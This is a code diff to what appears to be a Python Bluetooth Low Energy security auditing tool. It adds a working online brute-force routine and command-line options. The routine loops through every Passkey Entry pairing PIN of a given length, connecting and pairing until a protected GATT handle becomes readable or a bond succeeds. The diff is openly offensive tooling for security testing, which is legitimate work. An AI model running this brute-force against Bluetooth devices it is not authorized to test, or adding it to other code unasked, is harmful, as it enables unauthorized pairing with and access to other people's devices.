@@ -2441,6 +2441,77 @@ async def pair(client, backend="bleak", suggest_reaudit=True, passkey=None):
     return bool(ok)
 
 
+def _fmt_duration(seconds):
+    """Human duration: 45s / 12m 30s / 3h 20m."""
+    seconds = int(max(0, seconds))
+    if seconds < 60:
+        return f"{seconds}s"
+    if seconds < 3600:
+        return f"{seconds // 60}m {seconds % 60:02d}s"
+    return f"{seconds // 3600}h {(seconds % 3600) // 60:02d}m"
+
+
+async def passkey_bruteforce(args, handle, uuid, digits, adapter_kw):
+    """ONLINE brute-force of a Passkey-Entry pairing PIN (LE Legacy). For each
+    candidate PIN it does a full connect → pair (KeyboardOnly agent) → test →
+    RemoveDevice, stopping when the target handle becomes readable (read) or the
+    bond is created (pair). Slow by nature (one SMP handshake per PIN) and prints
+    a live ETA derived from the measured per-attempt cost. Linux/BlueZ only."""
+    if not IS_LINUX or args.backend == "bluepy":
+        print("[ERROR] --passkey-brute needs Linux with the bleak backend (BlueZ SMP).")
+        return
+    space = 10 ** digits
+    want_read = handle is not None or uuid is not None
+    print(f"[WARNING] ONLINE passkey brute-force over {space} PIN(s) ({digits} digits).")
+    print(f"          Each attempt is a full connect + SMP pair + RemoveDevice "
+          f"(~seconds). The whole space can take HOURS, and many devices lock out "
+          f"after repeated failures. Ctrl+C to stop. Offline sniff+crackle (LE Legacy) "
+          f"is the fast alternative when you have a BLE sniffer.")
+    t0 = time.monotonic()
+    found = None
+    for pk in range(space):
+        attempt = pk + 1
+        await _bluez_remove_device(args.mac, args.iface)   # fresh state each try
+        client = BleakClient(args.mac, timeout=args.connect_timeout, **adapter_kw)
+        value = None
+        try:
+            await asyncio.wait_for(client.connect(), timeout=max(8, args.connect_timeout))
+            async with _bluez_pairing_agent(passkey=pk):
+                with contextlib.suppress(Exception):
+                    await client.pair()
+            if want_read:
+                with contextlib.suppress(Exception):
+                    kind, obj = resolve(client, handle, uuid)
+                    data = (bytes(await client.read_gatt_descriptor(obj.handle))
+                            if kind == "desc" else bytes(await client.read_gatt_char(obj)))
+                    value = data
+            else:
+                if await _bluez_is_bonded(args.mac, args.iface):
+                    value = b""
+        except Exception:  # noqa: BLE001 — a failed PIN just moves to the next
+            pass
+        finally:
+            with contextlib.suppress(Exception):
+                await client.disconnect()
+        if value is not None:
+            found = pk
+            print(f"\n[FOUND] passkey = {pk:0{digits}d}  (after {attempt} attempt(s), "
+                  f"{_fmt_duration(time.monotonic() - t0)}).")
+            if want_read and value:
+                print(f"0x{(handle if handle is not None else obj.handle):04x} : {read_display(value)}")
+            break
+        elapsed = time.monotonic() - t0
+        per = elapsed / attempt
+        if attempt <= 3 or attempt % 5 == 0:
+            eta = (space - attempt) * per
+            print(f"[{attempt}/{space}] ~{per:.1f}s/try · elapsed {_fmt_duration(elapsed)} · "
+                  f"ETA for the rest ~{_fmt_duration(eta)}", flush=True)
+    if found is None:
+        print(f"[NOT FOUND] exhausted {space} PIN(s) in {_fmt_duration(time.monotonic() - t0)}.")
+    with contextlib.suppress(Exception):
+        await _bluez_remove_device(args.mac, args.iface)   # clean up the bond we created
+
+
 async def unpair(client, backend="bleak", iface="0"):
     """Removes the pairing/bonding with the device. On Linux bleak's unpair() return
     value is unreliable (it often reports failure even when the bond was removed), so
@@ -3710,6 +3781,11 @@ def build_parser():
     read_p.add_argument("--passkey", type=lambda s: int(s), metavar="PIN",
                         help="With --pair: Passkey Entry pairing with this PIN (e.g. --passkey 0 "
                              "for \"0000\"); KeyboardOnly agent (Linux/BlueZ). Default: Just Works.")
+    read_p.add_argument("--passkey-brute", type=int, metavar="DIGITS", dest="passkey_brute",
+                        help="With --pair: ONLINE brute-force of the Passkey over all PINs of DIGITS "
+                             "digits (e.g. 4 → 0000-9999), stopping when the target handle becomes "
+                             "readable. ⚠️ SLOW (one full connect+pair+remove per PIN) and may trip "
+                             "device lockout — see the warning/ETA it prints. Linux/BlueZ.")
 
     write_p = sub.add_parser("write", help="Write to a characteristic or a descriptor")
     write_p.add_argument("mac")
@@ -3736,6 +3812,9 @@ def build_parser():
     pair_p.add_argument("--passkey", type=lambda s: int(s), metavar="PIN",
                         help="Pair via Passkey Entry with this PIN (e.g. --passkey 0 for \"0000\"); "
                              "registers a KeyboardOnly agent (Linux/BlueZ). Default: Just Works.")
+    pair_p.add_argument("--passkey-brute", type=int, metavar="DIGITS", dest="passkey_brute",
+                        help="ONLINE brute-force of the Passkey over all PINs of DIGITS digits, "
+                             "stopping when the bond succeeds. ⚠️ SLOW — see the warning/ETA. Linux/BlueZ.")
 
     unpair_p = sub.add_parser("unpair", help="Remove the pairing/bonding with the device")
     unpair_p.add_argument("mac")
@@ -3851,6 +3930,16 @@ async def main(args):
     if args.command not in ("info", "shell", "audit", "pair", "unpair", "report", "listen") and handle is None and uuid is None:
         print("[ERROR] Provide a handle (positional or --hex) or --uuid.")
         sys.exit(1)
+
+    if getattr(args, "passkey_brute", None) is not None:
+        if getattr(args, "passkey", None) is not None:
+            print("[ERROR] Use either --passkey or --passkey-brute, not both.")
+            sys.exit(1)
+        if args.passkey_brute < 1:
+            print("[ERROR] --passkey-brute DIGITS must be >= 1.")
+            sys.exit(1)
+        await passkey_bruteforce(args, handle, uuid, args.passkey_brute, adapter_kw)
+        return
 
     if args.command == "read" and getattr(args, "raw", False):
         # Raw read by handle = direct ATT -> bluepy mandatory (bleak only reads
